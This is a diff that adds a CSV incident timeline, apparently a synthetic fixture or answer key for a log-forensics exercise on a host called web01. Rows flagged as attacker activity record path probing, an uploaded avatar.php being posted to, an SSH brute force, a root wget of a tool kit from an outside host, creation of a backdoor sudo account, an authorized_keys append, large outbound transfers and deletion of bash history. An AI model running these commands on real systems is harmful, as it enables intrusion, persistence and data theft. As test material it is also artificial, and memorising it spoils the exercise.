@@ -1,0 +1,117 @@
+time_utc,attacker,kind,host,ip,user,summary,evidence
+2026-11-10 01:00:00,,web_request,,192.0.2.10,,192.0.2.10 GET / -> 200,access.log:1
+2026-11-10 01:03:10,,web_request,,192.0.2.11,,192.0.2.11 GET /pricing -> 200,access.log:2
+2026-11-10 01:05:00,,ssh_login,web01,10.0.1.8,admin,admin logged in over SSH (publickey) from 10.0.1.8,auth.log:1
+2026-11-10 01:05:40,,sudo,web01,,admin,admin ran as root: /usr/bin/apt-get update,auth.log:2
+2026-11-10 01:06:20,,web_request,,192.0.2.12,,192.0.2.12 GET /assets/site.css -> 200,access.log:3
+2026-11-10 01:07:00,,sudo,web01,,admin,admin ran as root: /usr/bin/crontab -e,auth.log:3
+2026-11-10 01:08:20,,sudo,web01,,admin,admin ran as root: /usr/bin/curl -fsS https://repo.example.org/key.asc -o /root/key.asc,auth.log:4
+2026-11-10 01:09:30,,web_request,,192.0.2.13,,192.0.2.13 GET /contact -> 200,access.log:4
+2026-11-10 01:10:00,,connection,10.0.5.20,,,"10.0.5.20 connected to 10.0.5.30:5432, sent 180,000,000 bytes",conn.log:1
+2026-11-10 01:11:40,,connection,10.0.5.20,,,"10.0.5.20 connected to 192.0.2.200:443, sent 48,000 bytes",conn.log:2
+2026-11-10 01:12:40,,web_request,,192.0.2.14,,192.0.2.14 GET / -> 200,access.log:5
+2026-11-10 01:15:00,,ssh_failure,web01,10.0.1.31,lena,lena failed to log in over SSH (password) from 10.0.1.31,auth.log:5
+2026-11-10 01:15:08,,ssh_failure,web01,10.0.1.31,lena,lena failed to log in over SSH (password) from 10.0.1.31,auth.log:6
+2026-11-10 01:15:15,,ssh_login,web01,10.0.1.31,lena,lena logged in over SSH (password) from 10.0.1.31,auth.log:7
+2026-11-10 01:15:50,,web_request,,192.0.2.15,,192.0.2.15 GET /pricing -> 200,access.log:6
+2026-11-10 01:19:00,,web_request,,192.0.2.16,,192.0.2.16 GET /assets/site.css -> 200,access.log:7
+2026-11-10 01:20:00,,web_request,,192.0.2.12,,192.0.2.12 GET /favicon.ico -> 404,access.log:8
+2026-11-10 01:22:10,,web_request,,192.0.2.10,,192.0.2.10 GET /contact -> 200,access.log:9
+2026-11-10 01:25:20,,web_request,,192.0.2.11,,192.0.2.11 GET / -> 200,access.log:10
+2026-11-10 01:28:30,,web_request,,192.0.2.12,,192.0.2.12 GET /pricing -> 200,access.log:11
+2026-11-10 01:31:40,,web_request,,192.0.2.13,,192.0.2.13 GET /assets/site.css -> 200,access.log:12
+2026-11-10 01:34:50,,web_request,,192.0.2.14,,192.0.2.14 GET /contact -> 200,access.log:13
+2026-11-10 01:38:00,,web_request,,192.0.2.15,,192.0.2.15 GET / -> 200,access.log:14
+2026-11-10 01:40:00,yes,web_request,,203.0.113.66,,203.0.113.66 GET /admin0 -> 404,access.log:15
+2026-11-10 01:40:02,yes,web_request,,203.0.113.66,,203.0.113.66 GET /backup1 -> 404,access.log:16
+2026-11-10 01:40:04,yes,web_request,,203.0.113.66,,203.0.113.66 GET /old2 -> 404,access.log:17
+2026-11-10 01:40:06,yes,web_request,,203.0.113.66,,203.0.113.66 GET /.git3 -> 404,access.log:18
+2026-11-10 01:40:08,yes,web_request,,203.0.113.66,,203.0.113.66 GET /wp-login.php4 -> 404,access.log:19
+2026-11-10 01:40:10,yes,web_request,,203.0.113.66,,203.0.113.66 GET /admin5 -> 404,access.log:20
+2026-11-10 01:40:12,yes,web_request,,203.0.113.66,,203.0.113.66 GET /backup6 -> 404,access.log:21
+2026-11-10 01:40:14,yes,web_request,,203.0.113.66,,203.0.113.66 GET /old7 -> 404,access.log:22
+2026-11-10 01:40:16,yes,web_request,,203.0.113.66,,203.0.113.66 GET /.git8 -> 404,access.log:23
+2026-11-10 01:40:18,yes,web_request,,203.0.113.66,,203.0.113.66 GET /wp-login.php9 -> 404,access.log:24
+2026-11-10 01:40:20,yes,web_request,,203.0.113.66,,203.0.113.66 GET /admin10 -> 404,access.log:25
+2026-11-10 01:40:22,yes,web_request,,203.0.113.66,,203.0.113.66 GET /backup11 -> 404,access.log:26
+2026-11-10 01:40:24,yes,web_request,,203.0.113.66,,203.0.113.66 GET /old12 -> 404,access.log:27
+2026-11-10 01:40:26,yes,web_request,,203.0.113.66,,203.0.113.66 GET /.git13 -> 404,access.log:28
+2026-11-10 01:40:28,yes,web_request,,203.0.113.66,,203.0.113.66 GET /wp-login.php14 -> 404,access.log:29
+2026-11-10 01:40:30,yes,web_request,,203.0.113.66,,203.0.113.66 GET /admin15 -> 404,access.log:30
+2026-11-10 01:40:32,yes,web_request,,203.0.113.66,,203.0.113.66 GET /backup16 -> 404,access.log:31
+2026-11-10 01:40:34,yes,web_request,,203.0.113.66,,203.0.113.66 GET /old17 -> 404,access.log:32
+2026-11-10 01:40:36,yes,web_request,,203.0.113.66,,203.0.113.66 GET /.git18 -> 404,access.log:33
+2026-11-10 01:40:38,yes,web_request,,203.0.113.66,,203.0.113.66 GET /wp-login.php19 -> 404,access.log:34
+2026-11-10 01:40:40,yes,web_request,,203.0.113.66,,203.0.113.66 GET /admin20 -> 404,access.log:35
+2026-11-10 01:40:42,yes,web_request,,203.0.113.66,,203.0.113.66 GET /backup21 -> 404,access.log:36
+2026-11-10 01:40:44,yes,web_request,,203.0.113.66,,203.0.113.66 GET /old22 -> 404,access.log:37
+2026-11-10 01:40:46,yes,web_request,,203.0.113.66,,203.0.113.66 GET /.git23 -> 404,access.log:38
+2026-11-10 01:40:48,yes,web_request,,203.0.113.66,,203.0.113.66 GET /wp-login.php24 -> 404,access.log:39
+2026-11-10 01:41:10,,web_request,,192.0.2.16,,192.0.2.16 GET /pricing -> 200,access.log:40
+2026-11-10 01:44:20,,web_request,,192.0.2.10,,192.0.2.10 GET /assets/site.css -> 200,access.log:41
+2026-11-10 01:45:00,yes,web_request,,203.0.113.66,,203.0.113.66 POST /profile/avatar -> 302,access.log:42
+2026-11-10 01:45:30,yes,web_request,,203.0.113.66,,203.0.113.66 POST /uploads/avatar.php -> 200,access.log:43
+2026-11-10 01:45:50,yes,web_request,,203.0.113.66,,203.0.113.66 POST /uploads/avatar.php -> 200,access.log:44
+2026-11-10 01:46:10,yes,web_request,,203.0.113.66,,203.0.113.66 POST /uploads/avatar.php -> 200,access.log:45
+2026-11-10 01:47:30,,web_request,,192.0.2.11,,192.0.2.11 GET /contact -> 200,access.log:46
+2026-11-10 01:50:40,,web_request,,192.0.2.12,,192.0.2.12 GET / -> 200,access.log:47
+2026-11-10 01:53:50,,web_request,,192.0.2.13,,192.0.2.13 GET /pricing -> 200,access.log:48
+2026-11-10 01:57:00,,web_request,,192.0.2.14,,192.0.2.14 GET /assets/site.css -> 200,access.log:49
+2026-11-10 02:00:00,yes,ssh_failure,web01,203.0.113.66,root,root failed to log in over SSH (password) from 203.0.113.66,auth.log:8
+2026-11-10 02:00:04,yes,ssh_failure,web01,203.0.113.66,test,test failed to log in over SSH (password) from 203.0.113.66,auth.log:9
+2026-11-10 02:00:08,yes,ssh_failure,web01,203.0.113.66,oracle,oracle failed to log in over SSH (password) from 203.0.113.66,auth.log:10
+2026-11-10 02:00:10,,web_request,,192.0.2.15,,192.0.2.15 GET /contact -> 200,access.log:50
+2026-11-10 02:00:12,yes,ssh_failure,web01,203.0.113.66,backup,backup failed to log in over SSH (password) from 203.0.113.66,auth.log:11
+2026-11-10 02:00:16,yes,ssh_failure,web01,203.0.113.66,root,root failed to log in over SSH (password) from 203.0.113.66,auth.log:12
+2026-11-10 02:00:20,yes,ssh_failure,web01,203.0.113.66,test,test failed to log in over SSH (password) from 203.0.113.66,auth.log:13
+2026-11-10 02:00:24,yes,ssh_failure,web01,203.0.113.66,oracle,oracle failed to log in over SSH (password) from 203.0.113.66,auth.log:14
+2026-11-10 02:00:28,yes,ssh_failure,web01,203.0.113.66,backup,backup failed to log in over SSH (password) from 203.0.113.66,auth.log:15
+2026-11-10 02:00:40,yes,ssh_failure,web01,203.0.113.66,deploy,deploy failed to log in over SSH (password) from 203.0.113.66,auth.log:16
+2026-11-10 02:00:45,yes,ssh_failure,web01,203.0.113.66,deploy,deploy failed to log in over SSH (password) from 203.0.113.66,auth.log:17
+2026-11-10 02:00:50,yes,ssh_failure,web01,203.0.113.66,deploy,deploy failed to log in over SSH (password) from 203.0.113.66,auth.log:18
+2026-11-10 02:00:55,yes,ssh_failure,web01,203.0.113.66,deploy,deploy failed to log in over SSH (password) from 203.0.113.66,auth.log:19
+2026-11-10 02:01:00,yes,ssh_failure,web01,203.0.113.66,deploy,deploy failed to log in over SSH (password) from 203.0.113.66,auth.log:20
+2026-11-10 02:01:05,yes,ssh_failure,web01,203.0.113.66,deploy,deploy failed to log in over SSH (password) from 203.0.113.66,auth.log:21
+2026-11-10 02:01:10,yes,ssh_failure,web01,203.0.113.66,deploy,deploy failed to log in over SSH (password) from 203.0.113.66,auth.log:22
+2026-11-10 02:01:15,yes,ssh_failure,web01,203.0.113.66,deploy,deploy failed to log in over SSH (password) from 203.0.113.66,auth.log:23
+2026-11-10 02:01:20,yes,ssh_failure,web01,203.0.113.66,deploy,deploy failed to log in over SSH (password) from 203.0.113.66,auth.log:24
+2026-11-10 02:01:25,yes,ssh_failure,web01,203.0.113.66,deploy,deploy failed to log in over SSH (password) from 203.0.113.66,auth.log:25
+2026-11-10 02:01:30,yes,ssh_failure,web01,203.0.113.66,deploy,deploy failed to log in over SSH (password) from 203.0.113.66,auth.log:26
+2026-11-10 02:01:35,yes,ssh_failure,web01,203.0.113.66,deploy,deploy failed to log in over SSH (password) from 203.0.113.66,auth.log:27
+2026-11-10 02:01:40,yes,ssh_failure,web01,203.0.113.66,deploy,deploy failed to log in over SSH (password) from 203.0.113.66,auth.log:28
+2026-11-10 02:01:45,yes,ssh_failure,web01,203.0.113.66,deploy,deploy failed to log in over SSH (password) from 203.0.113.66,auth.log:29
+2026-11-10 02:01:55,yes,ssh_login,web01,203.0.113.66,deploy,deploy logged in over SSH (password) from 203.0.113.66,auth.log:30
+2026-11-10 02:03:20,yes,sudo,web01,,deploy,deploy ran as root: /usr/bin/wget http://198.51.100.40/kit.tgz -O /tmp/kit.tgz,auth.log:31
+2026-11-10 02:03:20,,web_request,,192.0.2.16,,192.0.2.16 GET / -> 200,access.log:51
+2026-11-10 02:03:20,,connection,10.0.5.20,,,"10.0.5.20 connected to 198.51.100.40:80, sent 900 bytes",conn.log:3
+2026-11-10 02:05:00,yes,sudo,web01,,deploy,deploy ran as root: /usr/sbin/useradd -m -s /bin/bash svc-sync,auth.log:32
+2026-11-10 02:05:01,yes,user_created,web01,,svc-sync,account svc-sync created,auth.log:33
+2026-11-10 02:05:20,yes,sudo,web01,,deploy,deploy ran as root: /usr/sbin/usermod -aG sudo svc-sync,auth.log:34
+2026-11-10 02:05:21,yes,group_added,web01,,svc-sync,svc-sync added to group sudo,auth.log:35
+2026-11-10 02:06:30,yes,sudo,web01,,deploy,deploy ran as root: /usr/bin/tee -a /root/.ssh/authorized_keys,auth.log:36
+2026-11-10 02:06:30,,web_request,,192.0.2.10,,192.0.2.10 GET /pricing -> 200,access.log:52
+2026-11-10 02:07:40,yes,sudo,web01,,deploy,deploy ran as root: /usr/bin/crontab /tmp/job,auth.log:37
+2026-11-10 02:09:40,,web_request,,192.0.2.11,,192.0.2.11 GET /assets/site.css -> 200,access.log:53
+2026-11-10 02:11:40,yes,ssh_login,web01,203.0.113.66,svc-sync,svc-sync logged in over SSH (password) from 203.0.113.66,auth.log:38
+2026-11-10 02:12:50,,web_request,,192.0.2.12,,192.0.2.12 GET /contact -> 200,access.log:54
+2026-11-10 02:16:00,,web_request,,192.0.2.13,,192.0.2.13 GET / -> 200,access.log:55
+2026-11-10 02:19:10,,web_request,,192.0.2.14,,192.0.2.14 GET /pricing -> 200,access.log:56
+2026-11-10 02:22:20,,web_request,,192.0.2.15,,192.0.2.15 GET /assets/site.css -> 200,access.log:57
+2026-11-10 02:25:30,,web_request,,192.0.2.16,,192.0.2.16 GET /contact -> 200,access.log:58
+2026-11-10 02:28:40,,web_request,,192.0.2.10,,192.0.2.10 GET / -> 200,access.log:59
+2026-11-10 02:30:00,yes,sudo,web01,,svc-sync,svc-sync ran as root: /usr/bin/tar czf /tmp/db.tgz /var/lib/app,auth.log:39
+2026-11-10 02:31:40,yes,connection,10.0.5.20,,,"10.0.5.20 connected to 198.51.100.40:443, sent 190,000,000 bytes",conn.log:4
+2026-11-10 02:31:50,,web_request,,192.0.2.11,,192.0.2.11 GET /pricing -> 200,access.log:60
+2026-11-10 02:35:00,,web_request,,192.0.2.12,,192.0.2.12 GET /assets/site.css -> 200,access.log:61
+2026-11-10 02:38:10,,web_request,,192.0.2.13,,192.0.2.13 GET /contact -> 200,access.log:62
+2026-11-10 02:38:20,yes,connection,10.0.5.20,,,"10.0.5.20 connected to 198.51.100.40:443, sent 85,000,000 bytes",conn.log:5
+2026-11-10 02:41:20,,web_request,,192.0.2.14,,192.0.2.14 GET / -> 200,access.log:63
+2026-11-10 02:44:30,,web_request,,192.0.2.15,,192.0.2.15 GET /pricing -> 200,access.log:64
+2026-11-10 02:45:00,yes,sudo,web01,,svc-sync,svc-sync ran as root: /usr/bin/rm -f /home/deploy/.bash_history,auth.log:40
+2026-11-10 02:47:40,,web_request,,192.0.2.16,,192.0.2.16 GET /assets/site.css -> 200,access.log:65
+2026-11-10 02:50:50,,web_request,,192.0.2.10,,192.0.2.10 GET /contact -> 200,access.log:66
+2026-11-10 02:54:00,,web_request,,192.0.2.11,,192.0.2.11 GET / -> 200,access.log:67
+2026-11-10 02:57:10,,web_request,,192.0.2.12,,192.0.2.12 GET /pricing -> 200,access.log:68
+2026-11-10 03:00:20,,web_request,,192.0.2.13,,192.0.2.13 GET /assets/site.css -> 200,access.log:69
+2026-11-10 03:03:30,,web_request,,192.0.2.14,,192.0.2.14 GET /contact -> 200,access.log:70
+2026-11-10 07:00:00,,ssh_login,web01,10.0.1.44,deploy,deploy logged in over SSH (password) from 10.0.1.44,auth.log:41
